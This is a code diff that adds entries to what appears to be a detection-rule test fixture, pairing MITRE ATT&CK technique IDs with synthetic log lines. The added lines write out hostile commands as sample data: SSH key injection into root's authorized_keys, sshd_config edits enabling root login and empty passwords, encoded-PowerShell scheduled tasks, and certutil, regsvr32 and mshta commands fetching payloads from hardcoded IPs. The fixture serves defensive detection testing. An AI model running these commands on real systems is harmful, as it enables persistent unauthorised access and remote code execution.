@@ -1462,4 +1462,30 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1071.001", desc: "PowerShell opens a wss connection through ClientWebSocket", line: "<134>Aug 29 09:11:00 wks41 sysmon: powershell.exe opened wss://45.9.148.99:8443/hub via ClientWebSocket, 4,120 bytes exchanged" },
   { technique: "T1071.001", desc: "PRIVMSG to an IRC channel on 6667", line: "<134>Aug 29 09:15:00 fw01 zeek: conn 10.20.4.12:51204 -> 45.9.148.99:6667 tcp \u2014 PRIVMSG #botnet :task 4412" },
   { technique: "T1071.001", desc: "Outbound IRC on 6697 named as a botnet command channel", line: "<134>Aug 29 09:16:00 ids01 suricata: outbound to destination port 6697 from 10.20.4.12 \u2014 IRC botnet command channel" },
+
+  // ── 2.1196.0 — the persistence cluster ────────────────────────────────
+  // Five techniques shipped under two names each. The rewrites all moved the
+  // same way: off a word the log would have to volunteer (persist, backdoor,
+  // malicious, tamper, anomaly) and onto the artefact the technique leaves.
+  { technique: "T1098.004", desc: "Public key appended to root's authorized_keys under a root uid", line: "<134>Aug 31 05:22:11 web01 auditd: type=SYSCALL syscall=257 comm=\"bash\" exe=\"/bin/bash\" uid=0 key=sshkeys name=\"/root/.ssh/authorized_keys\" append" },
+  { technique: "T1098.004", desc: "Key appended to a service account's authorized_keys with a shell redirect", line: "<134>Aug 31 05:22:12 db02 shell: echo 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQC8fake' >> /home/deploy/.ssh/authorized_keys" },
+  { technique: "T1556.001", desc: "PermitRootLogin flipped to yes in sshd_config with sed", line: "<134>Aug 31 05:22:13 app03 shell: sed -i 's/#PermitRootLogin prohibit-password/PermitRootLogin yes/' /etc/ssh/sshd_config" },
+  { technique: "T1556.001", desc: "PermitEmptyPasswords appended to sshd_config", line: "<134>Aug 31 05:22:14 app03 shell: echo 'PermitEmptyPasswords yes' >> /etc/ssh/sshd_config" },
+  { technique: "T1546.010", desc: "DLL path written into the AppInit_DLLs value", line: "<134>Aug 31 05:22:15 win10 sysmon: RegistryEvent (Value Set) TargetObject: HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows\\AppInit_DLLs Details: C:\\ProgramData\\svc\\hook.dll Image: C:\\Windows\\regsvr32.exe" },
+  { technique: "T1546.010", desc: "LoadAppInit_DLLs switch turned on", line: "<134>Aug 31 05:22:16 win10 sysmon: RegistryEvent (Value Set) TargetObject: HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows\\LoadAppInit_DLLs Details: DWORD (0x00000001) Image: C:\\Windows\\reg.exe" },
+  { technique: "T1546.002", desc: "SCRNSAVE.EXE pointed at an .exe in a user profile", line: "<134>Aug 31 05:22:17 win11 sysmon: RegistryEvent (Value Set) TargetObject: HKU\\S-1-5-21-3\\Control Panel\\Desktop\\SCRNSAVE.EXE Details: C:\\Users\\bob\\AppData\\Roaming\\updater.exe Image: C:\\Windows\\reg.exe" },
+  { technique: "T1053.005", desc: "Scheduled task whose action carries an encoded PowerShell blob", line: "<134>Aug 31 05:22:18 win11 sysmon: Process Create Image: C:\\Windows\\System32\\schtasks.exe CommandLine: schtasks /create /tn Updater /tr \"powershell -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAA==\" /sc minute" },
+  { technique: "T1053.005", desc: "Register-ScheduledTask action built from an EncodedCommand", line: "<134>Aug 31 05:22:19 win11 powershell: Register-ScheduledTask -TaskName Sync -Action (New-ScheduledTaskAction -Execute pwsh -Argument '-EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAApAA==')" },
+  { technique: "T1137.001", desc: "PowerShell writes Word's Normal.dotm template", line: "<134>Aug 31 05:22:20 win11 sysmon: FileCreate Image: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe TargetFilename: C:\\Users\\bob\\AppData\\Roaming\\Microsoft\\Templates\\Normal.dotm" },
+  { technique: "T1137.001", desc: "wscript drops PERSONAL.XLSB into Excel's XLSTART folder", line: "<134>Aug 31 05:22:21 win11 sysmon: FileCreate Image: C:\\Windows\\System32\\wscript.exe TargetFilename: C:\\Users\\bob\\AppData\\Roaming\\Microsoft\\Excel\\XLSTART\\PERSONAL.XLSB" },
+  { technique: "T1053.005", desc: "Task registered through the COM interface with no schtasks.exe", line: "<134>Aug 31 05:22:22 win11 edr: Task registered via COM ITaskService RegisterTaskDefinition name=\\Microsoft\\Windows\\Sync hidden=true parent=explorer.exe" },
+  { technique: "T1543.002", desc: "Unit file written into /etc/systemd/system and reloaded", line: "<134>Aug 31 05:22:23 lin04 auditd: type=SYSCALL syscall=257 comm=\"systemctl\" name=\"/etc/systemd/system/updater.service\" exe=\"/usr/bin/systemctl\" daemon-reload" },
+
+  // The LOLBin lane, reached from the same batch: a certutil download raised
+  // five alerts, three of them generic. These pin the survivors.
+  { technique: "T1218", desc: "certutil -urlcache pulling an executable over HTTP", line: "<134>Aug 31 05:40:03 win11 sysmon: Process Create CommandLine: certutil.exe -urlcache -split -f http://185.9.148.99/a.exe C:\\Users\\Public\\a.exe" },
+  { technique: "T1218.010", desc: "regsvr32 fetching a remote COM scriptlet", line: "<134>Aug 31 05:40:04 win11 sysmon: Process Create CommandLine: regsvr32 /s /n /u /i:http://45.9.148.99/p.sct scrobj.dll" },
+  { technique: "T1218.005", desc: "mshta driving a javascript: URI into a remote scriptlet", line: "<134>Aug 31 05:40:05 win11 sysmon: Process Create CommandLine: mshta.exe javascript:a=GetObject('script:http://45.9.148.99/x.sct')" },
+  { technique: "T1027", desc: "base64 -d piped straight into bash", line: "<134>Aug 31 05:40:06 lin04 shell: echo ZWNobyBoaSB0aGVyZSBmcm9tIGJhc2U2NA== | base64 -d | bash" },
+  { technique: "T1027", desc: "Assembly.Load fed by FromBase64String, sink written first", line: "<134>Aug 31 05:40:07 win11 powershell: [Reflection.Assembly]::Load([Convert]::FromBase64String($b)) ; [x]::Run()" },
 ];
